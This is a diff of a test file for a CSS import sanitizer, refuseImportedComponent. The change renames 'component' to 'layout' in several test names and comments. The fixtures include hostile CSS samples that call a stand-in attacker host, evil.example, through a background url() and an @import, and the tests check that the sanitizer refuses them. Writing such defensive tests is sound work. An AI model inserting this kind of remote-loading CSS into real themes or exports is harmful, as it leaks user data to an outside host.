@@ -71,25 +71,25 @@ describe('refuseImportedTheme', () => {
 describe('refuseImportedComponent', () => {
 	beforeAll(installNodeEngine);
 
-	it('refuses a remote url() in component CSS', async () => {
+	it('refuses a remote url() in layout CSS', async () => {
 		// The component arm of the SAME zip was ungated while the theme arm was not.
-		// Hostile component CSS reaches the same preview <style> and every export, and
+		// Hostile layout CSS reaches the same preview <style> and every export, and
 		// the intended workflow — import, then insert the skeleton — is what fires it.
 		const r = await refuseImportedComponent('section.widget .leak{background:url(https://evil.example/?d)}', 'widget');
 		expect(r).not.toBeNull();
 		expect(r?.why).toMatch(/remote resource/);
 	});
 
-	it('refuses @import in component CSS', async () => {
+	it('refuses @import in layout CSS', async () => {
 		expect(await refuseImportedComponent("@import url(//evil.example/x);\nsection.w .a{color:red}", 'w')).not.toBeNull();
 	});
 
-	it('allows clean scoped component CSS', async () => {
+	it('allows clean scoped layout CSS', async () => {
 		expect(await refuseImportedComponent('section.widget .title{color:var(--text-heading)}', 'widget')).toBeNull();
 	});
 
 	it('allows a component whose class is named "javascript"', async () => {
-		// A code component naming a language class is exactly the shape that trips the
+		// A code layout naming a language class is exactly the shape that trips the
 		// `css-scheme` rule on a SELECTOR rather than on a URL.
 		expect(await refuseImportedComponent('section.code .javascript{color:var(--accent)}', 'code')).toBeNull();
 	});
